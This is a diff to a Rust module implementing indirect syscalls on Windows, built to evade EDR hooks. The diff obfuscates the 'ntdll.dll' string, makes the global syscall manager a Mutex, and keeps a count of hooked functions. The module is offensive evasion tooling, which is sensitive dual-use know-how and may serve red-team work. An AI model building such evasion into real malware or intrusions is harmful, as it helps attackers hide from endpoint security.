@@ -11,8 +11,8 @@
 //!
 //! # Why Indirect?
 //! ```text
-//! Direct:    Our Code → syscall → Kernel    (EDR sees: suspicious!)
-//! Indirect:  Our Code → JMP ntdll → syscall → Kernel  (EDR sees: normal ntdll call)
+//! Direct:    Our Code  syscall  Kernel    (EDR sees: suspicious!)
+//! Indirect:  Our Code  JMP ntdll  syscall  Kernel  (EDR sees: normal ntdll call)
 //! ```
 //!
 //! # Reference
@@ -85,7 +85,7 @@ impl IndirectSyscallManager {
 
         unsafe {
             // Get ntdll base address
-            let ntdll = CString::new("ntdll.dll").unwrap();
+            let ntdll = CString::new(obfstr::obfstr!("ntdll.dll").to_string()).unwrap();
             let handle = GetModuleHandleA(ntdll.as_ptr());
             
             if handle.is_null() {
@@ -124,7 +124,7 @@ impl IndirectSyscallManager {
         }
 
         self.initialized = true;
-        info!("[Syscalls] ✓ Resolved {} syscalls", self.syscall_cache.len());
+        info!("[Syscalls]  Resolved {} syscalls", self.syscall_cache.len());
         
         Ok(())
     }
@@ -133,7 +133,7 @@ impl IndirectSyscallManager {
     #[cfg(target_os = "windows")]
     pub fn resolve_ssn(&self, function_name: &str) -> Result<SyscallInfo, String> {
         unsafe {
-            let ntdll = CString::new("ntdll.dll").unwrap();
+            let ntdll = CString::new(obfstr::obfstr!("ntdll.dll").to_string()).unwrap();
             let handle = GetModuleHandleA(ntdll.as_ptr());
             
             if handle.is_null() {
@@ -237,47 +237,47 @@ impl IndirectSyscallManager {
     }
 }
 
-/// Global syscall manager instance
-static mut SYSCALL_MANAGER: Option<IndirectSyscallManager> = None;
+/// Global syscall manager instance (thread-safe via Mutex)
+static SYSCALL_MANAGER: std::sync::Mutex<Option<IndirectSyscallManager>> = std::sync::Mutex::new(None);
 
 /// Initialize indirect syscalls (call once at startup)
 pub fn init() -> bool {
-    unsafe {
-        if SYSCALL_MANAGER.is_some() {
-            return true;
+    let mut guard = match SYSCALL_MANAGER.lock() {
+        Ok(g) => g,
+        Err(e) => {
+            error!("[Syscalls] Mutex poisoned: {}", e);
+            return false;
         }
+    };
 
-        let mut manager = IndirectSyscallManager::new();
-        match manager.init() {
-            Ok(_) => {
-                let hook_count = manager.get_hook_count();
-                if hook_count > 0 {
-                    info!("[Syscalls] ⚠️ {} functions are hooked by EDR", hook_count);
-                }
-                SYSCALL_MANAGER = Some(manager);
-                true
+    if guard.is_some() {
+        return true;
+    }
+
+    let mut manager = IndirectSyscallManager::new();
+    match manager.init() {
+        Ok(_) => {
+            let hook_count = manager.get_hook_count();
+            if hook_count > 0 {
+                info!("[Syscalls]  {} functions are hooked by EDR", hook_count);
             }
-            Err(e) => {
-                error!("[Syscalls] Initialization failed: {}", e);
-                false
-            }
+            *guard = Some(manager);
+            true
+        }
+        Err(e) => {
+            error!("[Syscalls] Initialization failed: {}", e);
+            false
         }
     }
-}
-
-/// Get the global syscall manager
-pub fn get_manager() -> Option<&'static IndirectSyscallManager> {
-    unsafe { SYSCALL_MANAGER.as_ref() }
 }
 
 /// Check if a specific NT function is hooked
 pub fn is_function_hooked(name: &str) -> bool {
-    unsafe {
-        SYSCALL_MANAGER
-            .as_ref()
-            .and_then(|m| m.get_syscall(name))
-            .map_or(true, |info| info.is_hooked)
-    }
+    SYSCALL_MANAGER
+        .lock()
+        .ok()
+        .and_then(|g| g.as_ref().and_then(|m| m.get_syscall(name)).map(|info| info.is_hooked))
+        .unwrap_or(true) // Assume hooked if we can't check
 }
 
 #[cfg(test)]
